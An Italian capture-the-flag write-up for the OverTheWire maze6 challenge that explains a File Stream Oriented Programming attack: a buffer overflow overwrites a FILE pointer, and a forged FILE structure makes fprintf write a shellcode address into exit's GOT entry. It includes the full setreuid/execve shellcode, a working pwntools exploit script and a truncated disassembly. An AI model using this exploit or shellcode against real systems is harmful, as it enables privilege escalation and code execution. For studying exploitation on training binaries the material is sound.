@@ -1,0 +1,720 @@
+maze6 — File Stream Oriented Programming (FSOP)
+
+section .INTRODUZIONE
+
+;l'obiettivo della challenge maze6 è sfruttare una vulnerabilità di buffer overflow per alterare il comportamento di un programma che
+utilizza le funzioni della libreria standard C per la gestione dei flussi di output.
+
+;a differenza di un classico buffer overflow finalizzato alla sovrascrittura dell'indirizzo di ritorno, questa challenge permette di
+intervenire su un puntatore a struttura FILE, utilizzato successivamente da fprintf().
+
+;l'approccio adottato consiste nel:
+
+- Individuare e sfruttare il buffer overflow.
+- Sovrascrivere il puntatore fp.
+- Costruire una struttura FILE contraffatta (Fake FILE) all'interno del buffer controllato.
+- Sfruttare il meccanismo di gestione dell'output di glibc.
+- Sovrascrivere la GOT di exit con l'indirizzo di uno shellcode collocato in una variabile d'ambiente.
+- Ottenere una shell con i privilegi dell'utente successivo (tramite una setreuid16() esplicita nello shellcode, si veda section .SHELLCODE_NELLA_VARIABILE_D_AMBIENTE).
+
+;la tecnica utilizzata appartiene alla famiglia FSOP (File Stream Oriented Programming), che sfrutta la struttura interna degli oggetti
+FILE e il comportamento delle funzioni di gestione dei flussi di glibc.
+
+section .NOTA
+ 
+;questo writeup non ha finalità divulgative. Non è pensato per insegnare o diffondere tecniche di exploitation a chi non le
+possiede già: è un appunto tecnico personale, scritto per tenere traccia in modo ordinato delle proprie esperienze di reversing,
+malware analysis e vulnerability research/exploit development.
+ 
+;il target è una challenge didattica di un wargame (OverTheWire, ambiente "maze"), pensato esplicitamente per essere sfruttato a
+scopo di apprendimento, su un binario isolato messo a disposizione per questo. Nessuna parte di questo documento è riferita a
+sistemi, software o infrastrutture reali al di fuori di quell'ambiente controllato.
+
+section .ANALISI_DEL_PROGRAMMA
+
+_Reversing_del_codice:
+
+;l'analisi statica del binario permette di individuare la sequenza di operazioni eseguite dalla funzione main().
+
+    fp = fopen(argv[1], "a");
+    strcpy(buf, argv[2]);
+    memfrob(buf, strlen(buf));
+    fprintf(fp, "%s : %s\n", argv[1], buf);
+    exit(0);
+
+;fopen() apre il file specificato dal primo argomento e restituisce un puntatore a una struttura FILE. strcpy() copia il secondo argomento
+all'interno del buffer locale senza verificarne la lunghezza. memfrob() applica uno XOR con 0x2a a ogni byte della stringa. fprintf() utilizza il puntatore fp per gestire il flusso di output. exit(0) termina il programma.
+
+_La_funzione_memfrob():
+
+;la funzione memfrob() esegue una semplice trasformazione XOR con la costante 0x2a.
+
+for (int i = 0; i < strlen(buf); i++)
+    buf[i] ^= 0x2a;
+
+;xor è un'operazione reversibile: applicando due volte la stessa chiave si ottiene il valore originale. Per questo motivo è possibile predisporre preventivamente i byte del payload in modo da ottenere, dopo memfrob(), i valori desiderati. La trasformazione interessa tutti i byte precedenti al terminatore NUL.
+
+;nota sul byte 0x2a: poiché memfrob() ri-xora esattamente i byte copiati da strcpy(), un byte di payload che, dopo la nostra codifica XOR
+in fase di costruzione dell'exploit, risultasse pari a 0x2a produrrebbe un byte 0x00 nel buffer passato come argv[2], troncando
+prematuramente la strcpy() originale. Per questo il payload va verificato byte per byte prima dell'invio (si veda l'assert nello
+script in section .RISULTATO), scegliendo o aggiustando leggermente gli indirizzi coinvolti (HCF_ADDR, GOT_EXIT-prefix) qualora si
+verificasse la collisione.
+
+section .ANALISI_DEL_BUFFER_OVERFLOW
+
+_Individuazione_del_buffer:
+
+;dall'analisi del disassemblato di main() emerge che il buffer locale occupa 256 byte.
+
+;il puntatore fp è memorizzato immediatamente dopo il buffer.
+
+Stack frame
+
+buf                    [ebp-0x104]
+                       |
+                       | 256 byte
+                       |
+fp                     [ebp-0x004]
+saved EBP              [ebp]
+saved RET              [ebp+0x004]
+
+;il buffer inizia all'indirizzo ebp-0x104. Il puntatore fp si trova a offset 0x100 rispetto all'inizio del buffer. Il saved ebp si trova a offset 0x104. L'indirizzo di ritorno si trova a offset 0x108.
+
+_Indirizzi_osservati:
+
+Durante le analisi con gdb e ltrace è stato osservato il seguente
+layout:
+
+buf       = 0xffffd124
+fp        = 0xffffd224
+saved ebp = 0xffffd228
+saved ret = 0xffffd22c
+
+;gli indirizzi sono relativi all'esecuzione osservata e possono variare in presenza di differenti condizioni ambientali o di esecuzione.
+
+_La_sovrascrittura_di_fp:
+
+;l'obiettivo non è sovrascrivere direttamente l'indirizzo di ritorno, ma modificare il puntatore fp.
+
+;il puntatore viene impostato affinché faccia riferimento a una struttura FILE contraffatta collocata all'interno del buffer controllato.
+
+section .ANALISI_DELLA_STRUTTURA_FILE
+
+_Il_puntatore_FILE:
+
+;la funzione fopen() restituisce un puntatore a una struttura FILE gestita da glibc.
+
+;la funzione fprintf() riceve tale puntatore come primo argomento.
+
+fprintf(fp, "%s : %s\n", argv[1], buf);
+
+;la firma della funzione è int fprintf(FILE stream, const char format, ...). Il primo argomento identifica il flusso di output. Il secondo
+argomento specifica il formato. I successivi argomenti forniscono i dati utilizzati dai marcatori di formato. Nel nostro caso il flusso
+viene controllato attraverso il puntatore fp.
+
+_Analisi_della_struttura_FILE_reale:
+
+;attraverso gdb è stata esaminata la struttura FILE restituita da fopen().
+
+x/40wx 0x804c010
+
+;sono stati individuati alcuni campi importanti:
+
+Offset    Campo                 Significato
+
+0x00      _flags                Flag dello stream
+0x04      _IO_read_ptr          Puntatore di lettura corrente
+0x08      _IO_read_end          Fine dell'area di lettura
+0x0c      _IO_read_base         Inizio dell'area di lettura
+0x10      _IO_write_base        Inizio dell'area di scrittura
+0x14      _IO_write_ptr         Posizione corrente di scrittura
+0x18      _IO_write_end         Fine dell'area di scrittura
+0x1c      _IO_buf_base          Inizio del buffer
+0x20      _IO_buf_end           Fine del buffer
+0x34      _chain                Collegamento ad altri stream
+0x38      _fileno               File descriptor
+0x4c      _lock                 Puntatore alla struttura di sincronizzazione
+0x5c      _wide_data            Dati relativi agli stream wide-oriented
+0x94      vtable                Tabella delle funzioni dello stream
+
+;gli offset sono relativi alla struttura FILE a 32 bit osservata nell'ambiente della challenge. La struttura effettiva comprende anche
+il puntatore alla vtable, appartenente alla struttura FILE estesa utilizzata da glibc.
+
+;identificazione della vtable
+
+p/x *(void **)(0x804c010 + 0x94)
+info symbol 0xf7fa27a8
+
+;risultato:
+
+_IO_file_jumps in section .data.rel.ro of /usr/lib32/libc.so.6
+
+;la vtable del flusso reale punta a _IO_file_jumps. Questo dato è utile per comprendere il percorso interno utilizzato da glibc nella
+gestione dello stream. La versione di glibc presente nell'ambiente è 2.43.
+
+_Verifica_empirica_dei_campi:
+
+;per confermare che i valori usati nella fake FILE non fossero arbitrari, è stato effettuato un dump diretto della struttura FILE
+reale restituita da fopen():
+
+(gdb) x/32xw 0x804c010
+0x804c010:	0xfbad3484	0x00000000	0x00000000	0x00000000
+0x804c020:	0x00000000	0x00000000	0x00000000	0x00000000
+0x804c030:	0x00000000	0x00000000	0x00000000	0x00000000
+0x804c040:	0x00000000	0xf7fa3c40	0x00000003	0x00000000
+0x804c050:	0x00000000	0x00000000	0x0804c0a8	0xffffffff
+0x804c060:	0xffffffff	0x00000000	0x0804c0b4	0x00000000
+0x804c070:	0x00000000	0xf7fa3c20	0x00000000	0x00000000
+0x804c080:	0x00000000	0x00000000	0x00000000	0x00000000
+
+;il confronto con gli offset della tabella precedente conferma:
+
+- offset 0x34 (_chain)      = 0xf7fa3c40  → usato come CHAIN
+- offset 0x38 (_fileno)     = 0x00000003  → usato come FILENO
+- offset 0x4c (_lock)       = 0x0804c0a8  → usato come LOCK
+- offset 0x5c (_wide_data)  = 0x0804c0b4  → usato come WIDE_DATA
+
+;i _flags reali osservati sono 0xfbad3484, non 0xfbad0000. Nella fake FILE si è scelto deliberatamente di azzerare i bit bassi
+(0xfbad0000 anziché 0xfbad3484) perché il byte meno significativo, in little endian, diventa 0x00: questo byte agisce da terminatore naturale per il secondo %s della format string, limitando la scrittura ai soli 4 byte di HCF_ADDR che lo precedono (si veda section .SFRUTTAMENTO, _Il_rapporto_tra_fake_FILE_e_GOT in .APPROFONDIMENTI).
+
+section .ANALISI_DELLE_PROTEZIONI
+
+L'analisi del binario con checksec ha evidenziato le seguenti caratteristiche:
+
+- RELRO: No RELRO.
+- Stack Canary: assente.
+- NX: disabilitato.
+- PIE: disabilitato.
+- FORTIFY: non abilitato.
+
+;l'assenza di RELRO rende modificabile la GOT. L'assenza di NX permette l'esecuzione di codice in memoria non marcata come non
+eseguibile. L'assenza di PIE mantiene fissi gli indirizzi delle sezioni del binario.
+
+_Individuazione_della_GOT_di_exit:
+
+objdump -R /maze/maze6 | grep exit
+
+0804b228 R_386_JUMP_SLOT   exit@GLIBC_2.0
+
+;l'indirizzo 0x0804b228 identifica la voce GOT associata alla funzione exit. L'obiettivo dell'exploit è sostituire il valore presente in
+questa posizione con l'indirizzo dello shellcode.
+
+section .SHELLCODE_NELLA_VARIABILE_D_AMBIENTE
+
+;invece di collocare lo shellcode direttamente nel buffer vulnerabile, viene utilizzata una variabile d'ambiente denominata HCF.
+
+;questa scelta permette di separare il codice eseguibile dalla struttura FILE contraffatta.
+
+;la variabile d'ambiente contiene lo shellcode e un'area NOP utilizzata per aumentare la tolleranza rispetto alla precisione dell'indirizzo di salto.
+
+;l'indirizzo della variabile viene individuato e verificato nell'ambiente di esecuzione.
+
+;il valore da inserire nella GOT di exit è l'indirizzo dello shellcode contenuto nella variabile HCF. La fake FILE non deve contenere lo
+shellcode: deve soltanto consentire di controllare il comportamento della gestione dell'output.
+
+_Composizione_dello_shellcode:
+
+;lo shellcode non si limita a un classico execve("/bin/sh"): esegue prima una setreuid16() esplicita, per garantire che la shell
+ottenuta abbia sia la ruid sia la euid dell'utente successivo (maze7), indipendentemente da eventuali bit setuid del binario.
+
+global _start
+section .text
+
+_start:
+
+    push   0x46          ;eax = 70 = __NR_setreuid16
+    pop    eax
+    xor    ebx,ebx
+    mov bx, 0x3a9f       ;0x3a9f = 15007 decimale = uid di maze7 -> ruid
+    xor    ecx,ecx
+    mov cx, 0x3a9f       ;-> euid
+    int    0x80
+
+    ; setreuid16(15007, 15007)
+
+    xor eax, eax
+
+    push eax
+    push 0x68732f2f
+    push 0x6e69622f
+    mov ebx, esp
+
+    ; argv = {"/bin//sh", NULL}
+    push eax             ;argv[1] = NULL
+    push ebx             ;argv[0] = &"/bin//sh"
+    mov ecx, esp         ;ecx = argv
+
+    ; envp = {NULL}
+    xor edx, edx
+    push edx
+    mov edx, esp         ;edx = envp
+
+    ; execve("/bin//sh", argv, envp)
+    mov al, 0x0b
+    int 0x80
+
+    ; Se execve fallisce, termina il processo
+    mov ebx, eax
+    xor eax, eax
+    inc eax
+    int 0x80
+
+;assemblaggio e verifica dei byte generati:
+
+nasm -f elf32 shell.asm
+ld -m elf_i386 -s -o shell shell.o
+objdump -d ./shell.o|grep '[0-9a-f]:'|grep -v 'file'|cut -f2 -d:|cut -f1-6 -d' '|tr -s ' '|tr '\t' ' '|sed 's/ $//g'|sed 's/ /\\x/g'|paste -d '' -s |sed 's/^/"/'|sed 's/$/"/g'
+
+;lo shellcode risultante, preceduto da un'area NOP di 100 byte per tollerare imprecisioni sull'indirizzo di salto, viene collocato
+nella variabile d'ambiente HCF:
+
+export HCF=$(python3 -c 'import sys; sys.stdout.buffer.write(
+    b"\x90"*100 +
+    b"\x6a\x46\x58\x31\xdb\x66\xbb\x9f\x3a\x31\xc9\x66\xb9\x9f\x3a\xcd\x80" +
+    b"\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53" +
+    b"\x89\xe1\x31\xd2\x52\x89\xe2\xb0\x0b\xcd\x80\x89\xc3\x31\xc0\x40\xcd\x80")')
+
+_Individuazione_dell_indirizzo_di_HCF:
+
+;l'indirizzo della variabile d'ambiente nello stack del processo target può essere verificato enumerando environ, ad esempio con
+un piccolo programma ausiliario eseguito nello stesso ambiente (stesso argv[0], stessa dimensione di ambiente):
+
+#include <stdlib.h>
+#include <stdio.h>
+
+extern char **environ;
+
+int main(void) {
+    char **p;
+
+    for (p = environ; *p != NULL; p++) {
+        printf("voce=%p [[stringa]]=%p contenuto=%s\n",
+               (void *)p, (void *)*p, *p);
+    }
+
+    return 0;
+}
+
+;questo permette di individuare l'indirizzo effettivo della stringa HCF=... nello spazio di indirizzamento del processo, da
+usare come HCF_ADDR nello script di exploit.
+
+section .COSTRUZIONE_DELLA_FAKE_FILE
+
+_La_disposizione_del_payload:
+
+;la struttura contraffatta viene collocata all'interno del buffer vulnerabile.
+
+;i primi quattro byte del buffer contengono l'indirizzo della variabile d'ambiente HCF.
+
+buf
+ │
+ ├── +0x00  indirizzo di HCF (4 byte)
+ │
+ ├── +0x04  inizio Fake FILE
+ │            _flags
+ │            _IO_read_ptr
+ │            _IO_read_end
+ │            _IO_read_base
+ │            _IO_write_base
+ │            _IO_write_ptr
+ │            _IO_write_end
+ │            ...
+ │
+ ├── +0x100 fp = buf + 4
+ │
+ ├── +0x104 saved EBP
+ │
+ └── +0x108 saved RET
+
+;i primi quattro byte contengono il valore che si desidera trasferire nella GOT. La struttura FILE contraffatta inizia a buf+4. Il
+puntatore fp viene sovrascritto affinché punti all'inizio della struttura contraffatta (buf+4, non al primo byte del buffer). In questo modo fprintf() interpreta i dati controllati come una struttura FILE.
+
+_Il_ruolo_dei_campi_di_output:
+
+;i campi fondamentali per la manipolazione del flusso sono:
+
+_IO_write_base
+_IO_write_ptr
+_IO_write_end
+
+;questi campi descrivono lo stato del buffer di output associato allo stream. Il loro controllo permette di intervenire sul comportamento
+interno delle funzioni di gestione dell'output. Il percorso effettivo seguito da glibc 2.43 e le condizioni che permettono la scrittura sulla GOT sono approfonditi in section .APPROFONDIMENTI.
+
+section .SFRUTTAMENTO
+
+_La_chiamata_fprintf():
+
+;la funzione utilizzata dal programma è:
+
+fprintf(fp, "%s : %s\n", argv[1], buf);
+
+;nel nostro caso:
+
+argv[1] = /tmp/bz
+buf     = HCF_ADDR + Fake FILE
+
+;La stringa di formato produce il nome del file, il separatore e il contenuto del buffer. Il prefisso "/tmp/bz :" occupa 10 byte. I
+primi quattro byte di buf rappresentano l'indirizzo dello shellcode. Il terminatore NUL presente all'inizio della fake FILE interrompe la
+lettura del secondo %s dopo i quattro byte dell'indirizzo.
+
+_Il_meccanismo_in_breve:
+ 
+;la scrittura prodotta da fprintf() è un unico flusso continuo di byte, scritto in sequenza a partire dall'indirizzo in
+_IO_write_ptr, che avanza byte per byte man mano che si scrive. Non esiste un salto tra un %s e l'altro: è tutto un solo nastro
+di byte consecutivi.
+ 
+;impostando _IO_write_base = _IO_write_ptr = GOT_EXIT - 10, si inizia a scrivere 10 byte prima della entry GOT. I primi 10 byte
+scritti sono esattamente il prefisso "/tmp/bz : " prodotto dal formato, e occupano lo spazio:
+ 
+    GOT_EXIT-10 ... GOT_EXIT-1    →  "/tmp/bz : "
+ 
+;una volta scritti questi 10 byte, il write pointer è avanzato di 10 posizioni ed è arrivato esattamente a GOT_EXIT. I byte
+successivi che fprintf() scrive sono il contenuto di buf (il secondo %s), i cui primi 4 byte sono proprio HCF_ADDR:
+ 
+    GOT_EXIT ... GOT_EXIT+3       →  i 4 byte di HCF_ADDR
+ 
+;il "-10" serve quindi solo a far coincidere il punto in cui comincia il contenuto di buf, nel flusso di output, con
+l'indirizzo fisico della GOT di exit. Subito dopo, il NUL presente nella fake FILE interrompe la scrittura, così che nella
+GOT finiscano esattamente e soltanto quei 4 byte.
+
+_La_destinazione_della_scrittura:
+
+;l'obiettivo è fare in modo che l'output controllato raggiunga la posizione della GOT di exit.
+
+GOT_EXIT = 0x0804b228
+HCF_ADDR = indirizzo dello shellcode
+
+;il posizionamento del buffer di output deve tenere conto dei 10 byte prodotti dal prefisso. I quattro byte successivi devono corrispondere
+al valore HCF_ADDR. Il meccanismo sfrutta la gestione interna del buffer FILE da parte di glibc.
+
+_La_codifica_XOR:
+
+;prima di passare il payload al programma, viene applicata una codifica XOR con 0x2a.
+
+encoded = bytes(byte ^ 0x2a for byte in payload)
+
+;la codifica è necessaria perché il programma applica successivamente memfrob() allo stesso buffer. L'applicazione di XOR con la stessa
+chiave annulla la trasformazione iniziale. In questo modo i valori desiderati vengono ripristinati prima dell'esecuzione di fprintf().
+
+;esempio di verifica manuale della codifica su GOT_EXIT, usato in fase di debug per controllare l'encoding prima di costruire
+il payload completo:
+
+>>> from pwn import p32, xor
+>>> target = p32(0x0804b228)        # GOT_EXIT
+>>> encoded = xor(target, 0x2a)
+>>> target.hex()
+'28b20408'
+>>> encoded.hex()
+'02982e22'
+
+;come atteso, ogni byte di GOT_EXIT xorato con 0x2a produce il corrispondente byte di encoded, verificando manualmente la
+reversibilità dell'operazione prima dell'esecuzione reale.
+
+section .RISULTATO
+
+;l'exploit è stato eseguito con successo.
+
+$ python3 exploit.py
+$ whoami
+maze7
+
+;la shell ottenuta appartiene all'utente maze7, grazie alla setreuid16() eseguita dallo shellcode prima della execve(). Il risultato conferma il successo della catena di sfruttamento e il raggiungimento
+dell'obiettivo della challenge.
+
+#!/usr/bin/env python3
+
+import os
+from pwn import p32
+
+# --------------------------------------------------
+# CONFIGURAZIONE
+# --------------------------------------------------
+
+TARGET = b"/maze/maze6"
+FILENAME = b"/tmp/bz"
+
+BUF_ADDR = 0xffffd124       # da verificare in esecuzione
+HCF_ADDR = 0xffffdf37       # indirizzo della variabile HCF
+
+GOT_EXIT = 0x0804b228
+
+# Dati del FILE reale osservato con GDB (si veda section .ANALISI_DELLA_STRUTTURA_FILE,
+# _Verifica_empirica_dei_campi)
+CHAIN     = 0xf7fa3c40
+FILENO    = 3
+LOCK      = 0x0804c0a8
+WIDE_DATA = 0x0804c0b4
+VTABLE    = 0xf7fa27a8
+
+# --------------------------------------------------
+# COSTRUZIONE FAKE FILE
+# --------------------------------------------------
+
+fake = bytearray(0x98)
+
+def put32(buf, offset, value):
+    buf[offset:offset+4] = p32(value)
+
+# _flags: magic glibc, con i bit bassi azzerati (si veda la nota in
+# _Verifica_empirica_dei_campi sul perché 0xfbad0000 e non il valore reale 0xfbad3484).
+put32(fake, 0x00, 0xfbad0000)
+
+# Buffer di output controllato
+prefix_len = len(FILENAME) + len(b" : ")
+write_base = GOT_EXIT - prefix_len
+
+put32(fake, 0x10, write_base)        # _IO_write_base
+put32(fake, 0x14, write_base)        # _IO_write_ptr
+put32(fake, 0x18, write_base + 400)  # _IO_write_end
+
+# Campi della struttura FILE
+put32(fake, 0x34, CHAIN)
+put32(fake, 0x38, FILENO)
+put32(fake, 0x4c, LOCK)
+put32(fake, 0x50, 0xffffffff)
+put32(fake, 0x54, 0xffffffff)
+put32(fake, 0x5c, WIDE_DATA)
+
+# Vtable autentica
+put32(fake, 0x94, VTABLE)
+
+# --------------------------------------------------
+# COSTRUZIONE BUFFER
+# --------------------------------------------------
+
+payload = p32(HCF_ADDR) + bytes(fake)
+
+# fp si trova a offset 256
+assert len(payload) <= 256
+
+payload += b"A" * (256 - len(payload))
+
+# fp deve puntare alla fake FILE, non all'indirizzo
+# del primo byte del buffer.
+payload += p32(BUF_ADDR + 4)
+
+# --------------------------------------------------
+# MEMFROB: XOR INVERSO
+# --------------------------------------------------
+
+encoded = bytes(byte ^ 0x2a for byte in payload)
+
+# strcpy non deve incontrare un NUL prima della fine.
+assert b"\x00" not in encoded
+
+# La stringa %s deve poter leggere l'indirizzo HCF.
+assert b"\x00" not in p32(HCF_ADDR)
+
+# --------------------------------------------------
+# ESECUZIONE
+# --------------------------------------------------
+
+argv = [TARGET, FILENAME, encoded]
+
+os.execve(TARGET, argv, os.environb.copy())
+
+section .APPROFONDIMENTI
+
+_Funzionamento_interno_di_glibc:
+
+;in questa sezione viene ricostruito il percorso interno seguito da fprintf() e dalla famiglia di funzioni _IO_* di glibc, per spiegare perché la struttura FILE contraffatta produce effettivamente una scrittura sulla GOT.
+
+_Il_dispatch_tramite_vtable:
+
+;fprintf(fp, ...) non scrive mai direttamente sullo stream. La chiamata viene instradata attraverso il puntatore a funzione fp->vtable->__xsputn.
+
+;nella fake FILE costruita dall'exploit il campo vtable (offset 0x94) non viene contraffatto: viene impostato al valore autentico _IO_file_jumps, osservato in precedenza sulla struttura FILE reale.
+
+;la conseguenza è che il dispatch porta comunque all'interno del vero _IO_file_xsputn() di glibc. Non si tratta quindi di un dirottamento dell'esecuzione tramite function pointer contraffatto (hijack di vtable), ma dello sfruttamento di un comportamento del codice legittimo di libc, che si fida ciecamente dei campi della struttura su cui opera.
+
+_Il_comportamento_di_IO_file_xsputn:
+
+;quando riceve dati da scrivere, _IO_file_xsputn() verifica anzitutto lo spazio disponibile nel buffer di output dello stream, calcolato come:
+
+spazio_disponibile = _IO_write_end - _IO_write_ptr
+
+;se i dati da scrivere rientrano in questo spazio, la funzione esegue una copia diretta (concettualmente equivalente a una memcpy) dei byte nella posizione indicata da _IO_write_ptr, quindi aggiorna il puntatore facendolo avanzare della quantità scritta.
+
+;questo percorso NON richiama una write() di sistema sul file descriptor: la scrittura avviene interamente in memoria, sulla base dell'indirizzo contenuto in _IO_write_ptr, senza alcuna verifica che tale indirizzo corrisponda a un buffer effettivamente allocato per lo
+stream.
+
+;è proprio questa assenza di verifica il punto sfruttato: i tre campi _IO_write_base, _IO_write_ptr e _IO_write_end, letti dalla fake FILE, possono essere impostati a piacere dall'attaccante per far credere alla funzione di scrivere nel proprio buffer, mentre in realtà scrive altrove.
+
+_Il_ruolo_dei_tre_campi_nell_exploit:
+
+;_IO_write_base e _IO_write_ptr vengono impostati entrambi a GOT_EXIT meno la lunghezza del prefisso prodotto dalla format string ("/tmp/bz : ", 10 byte). In questo modo la posizione di scrittura corrente coincide, byte per byte, con l'inizio della regione che precede la entry GOT di exit.
+
+;_IO_write_end viene impostato 400 byte oltre, un valore scelto solo per garantire che lo spazio disponibile calcolato da _IO_file_xsputn() risulti ampiamente sufficiente a contenere l'intero output prodotto da fprintf(). Questo costringe la funzione a seguire il percorso di
+copia diretta descritto sopra, evitando che venga invocata la logica di overflow/flush reale dello stream (che tenterebbe una vera write() di sistema e complicherebbe, se non impedirebbe, lo sfruttamento).
+
+_Le_condizioni_di_flush:
+
+;un flush effettivo verso il file descriptor avviene solo quando lo spazio disponibile nel buffer (secondo i campi della struttura) risulta insufficiente, oppure in chiusura esplicita dello stream. Dimensionando _IO_write_end abbondantemente oltre la quantità di dati attesa,
+l'exploit evita deliberatamente che queste condizioni si verifichino: l'intera operazione resta una scrittura in memoria.
+
+_Il_rapporto_tra_fake_FILE_e_GOT:
+
+;la combinazione dei due elementi precedenti è ciò che trasforma una primitiva di buffer overflow in una scrittura arbitraria: la fake FILE non contiene il payload da eseguire, ma dirotta la DESTINAZIONE di una scrittura che glibc esegue autonomamente, usando come dati
+l'output che fprintf() avrebbe comunque prodotto (il contenuto di argv[1] e di buf).
+
+;il contenuto scritto a partire da _IO_write_ptr è quindi il prefisso "/tmp/bz : " seguito dai primi byte di buf letti come stringa C: i 4 byte di HCF_ADDR, interrotti dal terminatore NUL presente subito dopo nella fake FILE (il campo _flags = 0xfbad0000, il cui byte meno
+significativo in little endian è 0x00). Questo fa sì che esattamente e soltanto i 4 byte di HCF_ADDR vadano a sovrascrivere la entry GOT di exit, senza byte aggiuntivi indesiderati.
+
+_Le_verifiche_sulla_vtable:
+
+;versioni più recenti di glibc introducono un controllo (_IO_vtable_check) che verifica, al momento della chiamata tramite vtable, che il puntatore alla vtable ricada in un intervallo di memoria noto e legittimo (tipicamente all'interno della libc stessa), per contrastare proprio gli attacchi FSOP classici basati su vtable contraffatte.
+
+;questa protezione non interviene nella tecnica qui descritta, perché la vtable non viene mai sostituita: l'exploit riutilizza l'indirizzo autentico di _IO_file_jumps. Il controllo di validità, verificando solo che il puntatore sia legittimo e non il contenuto dei campi di
+buffering (_IO_write_base/_IO_write_ptr/_IO_write_end), non rileva alcuna anomalia. La vulnerabilità sfruttata è quindi concettualmente indipendente dalle mitigazioni introdotte contro l'hijack diretto della vtable, e resta efficace anche in presenza di tali controlli, a
+condizione che RELRO sia disabilitato (GOT scrivibile) e che l'attaccante controlli un'area di memoria da cui costruire la struttura FILE contraffatta.
+
+section .Fake_FILE_e_FSOP
+
+;questa sezione riepiloga, campo per campo, quali elementi della struttura contraffatta sono indispensabili al funzionamento dell'exploit e quali sono presenti solo per coerenza con la struttura reale osservata, oltre alle ragioni per cui glibc accetta un flusso alterato in
+questo modo senza segnalare errori.
+
+_Campi_indispensabili:
+
+- _IO_write_base / _IO_write_ptr: determinano la destinazione della scrittura (GOT_EXIT meno il prefisso). Senza questi due campi impostati correttamente non si ottiene alcuna scrittura fuori dal buffer legittimo.
+- _IO_write_end: deve trovarsi sufficientemente oltre _IO_write_ptr da far risultare lo spazio disponibile maggiore della quantità di dati che fprintf() dovrà scrivere, così da forzare il percorso di copia diretta invece del flush.
+- vtable (offset 0x94): deve puntare a _IO_file_jumps (valore autentico) affinché il dispatch di __xsputn raggiunga la vera _IO_file_xsputn() invece di fallire o deviare altrove.
+
+_Campi_presenti_per_coerenza_strutturale:
+
+- _flags (0xfbad0000): valore "magico" atteso da glibc per riconoscere uno stream in uno stato coerente; il suo utilizzo principale nell'exploit, però, è incidentale, poiché il suo primo byte in little endian funge anche da terminatore naturale per il secondo %s, limitando la scrittura ai soli 4 byte di HCF_ADDR. Il valore reale osservato con gdb è 0xfbad3484 (si veda _Verifica_empirica_dei_campi): la differenza rispetto al valore usato è intenzionale.
+- _chain, _fileno, _lock, _wide_data: copiati dai valori osservati sulla struttura FILE reale (dump riportato in _Verifica_empirica_dei_campi) per evitare che eventuali accessi collaterali a questi campi, durante il ciclo di vita dello stream, causino un crash prima che la scrittura sulla GOT venga completata. Non partecipano direttamente al meccanismo di scrittura arbitraria.
+
+_Perché_glibc_accetta_il_flusso_alterato:
+
+;glibc non convalida che i campi di una struttura FILE puntata da un parametro corrispondano a un oggetto effettivamente restituito da fopen(): si limita a fidarsi del puntatore che riceve e a operare sui campi che trova a quell'indirizzo. Questo è vero in particolare per i campi di buffering, che non vengono mai confrontati con una regione di memoria "lecita" nota a priori.
+
+;l'unico controllo rilevante nelle glibc più recenti riguarda la vtable, e viene aggirato non contraffacendola, ma riutilizzando quella autentica: la tecnica sposta quindi il punto di attacco dal function pointer (bloccato dalle mitigazioni moderne) ai campi di stato del buffer (non protetti), ottenendo comunque una scrittura arbitraria attraverso codice di libc interamente legittimo.
+
+;questo è il motivo per cui la classe di vulnerabilità FSOP qui descritta, pur risalendo a tecniche note da tempo, resta rilevante anche su versioni di glibc che includono protezioni contro l'hijack classico della vtable: la primitiva sfruttata (scrittura diretta nel buffer di
+output in base a campi non verificati) è rimasta invariata.
+
+
+section .CONCLUSIONI
+
+;la challenge maze6 mostra come una vulnerabilità di buffer overflow possa essere sfruttata per manipolare non soltanto i dati e gli
+indirizzi di controllo presenti nello stack, ma anche le strutture interne utilizzate dalle librerie di sistema.
+
+;l'aspetto più interessante dell'esercizio è l'utilizzo di una struttura FILE contraffatta per intervenire sul comportamento di fprintf() e
+ottenere una scrittura sulla GOT.
+
+;l'exploit combina buffer overflow, manipolazione delle strutture interne di glibc, GOT overwrite, uno shellcode con cambio esplicito di uid (setreuid16) e la sua collocazione in una variabile
+d'ambiente.
+
+;il risultato dimostra quanto sia importante, durante l'analisi di un programma vulnerabile, comprendere non soltanto il codice applicativo,
+ma anche il funzionamento delle librerie utilizzate.
+
+
+section .REVERSING_DEL_DISASSEMBLATO
+
+[0x080491d6]> afv
+arg int argc @ ebp+0x8
+arg char ** argv @ ebp+0xc
+var FILE * fp @ ebp-0x4
+var char[256] buf @ ebp-0x104
+
+[0x080490c0]> s main
+[0x080491d6]> pdf
+
+0x080491d6      push ebp
+0x080491d7      mov ebp, esp
+0x080491d9      sub esp, 0x104
+0x080491df      cmp dword [argc], 3
+0x080491e3      je 0x80491ff
+
+"%s file2write2 string\n"
+
+;due parametri
+
+0x080491e5      mov eax, dword [argv]
+0x080491e8      mov eax, dword [eax]
+0x080491ea      push eax
+0x080491eb      push str._s_file2write2_string_n ; 0x804a008 ; "%s file2write2 string\n" ; const char *format
+0x080491f0      call sym.imp.printf
+
+;stampa usage
+
+0x080491f5      add esp, 8
+0x080491f8      push 0xffffffffffffffff
+0x080491fa      call sym.imp.exit
+
+;exit
+
+0x080491ff      mov eax, dword [argv]
+0x08049202      add eax, 4
+0x08049205      mov eax, dword [eax]
+0x08049207      push 0x804a01f
+0x0804920c      push eax
+0x0804920d      call sym.imp.fopen
+0x08049212      add esp, 8
+
+;fopen(argv[1])
+
+0x08049215      mov dword [fp], eax
+0x08049218      cmp dword [fp], 0
+0x0804921c      jne 0x8049232
+
+
+0x0804921e      push str.fopen
+0x08049223      call sym.imp.perror
+0x08049228      add esp, 4
+0x0804922b      push 0xffffffffffffffff
+0x0804922d      call sym.imp.exit
+
+;error e exit per fopen
+
+0x08049232      mov eax, dword [argv]
+0x08049235      add eax, 8
+0x08049238      mov eax, dword [eax]
+0x0804923a      push eax
+0x0804923b      lea eax, [buf]
+0x08049241      push eax
+0x08049242      call sym.imp.strcpy
+0x08049247      add esp, 8
+
+;potenziale bufferoverflow
+
+0x0804924a      lea eax, [buf]
+0x08049250      push eax
+0x08049251      call sym.imp.strlen
+0x08049256      add esp, 4
+
+;strlen di buf dopo la copia
+
+0x08049259      push eax
+0x0804925a      lea eax, [buf]
+0x08049260      push eax
+0x08049261      call sym.imp.memfrob
+0x08049266      add esp, 8
+
+;the  memfrob() function encrypts the first n bytes of the memory area s by exclusive-ORing each character with the number 42.  The  effect  can be reversed by using memfrob() on the encrypted memory area.
+
+;quindi copia prima argv[2] in buf, poi lo xora con 42
+
+0x08049269      mov eax, dword [argv]
+0x0804926c      add eax, 4
+0x0804926f      mov eax, dword [eax]
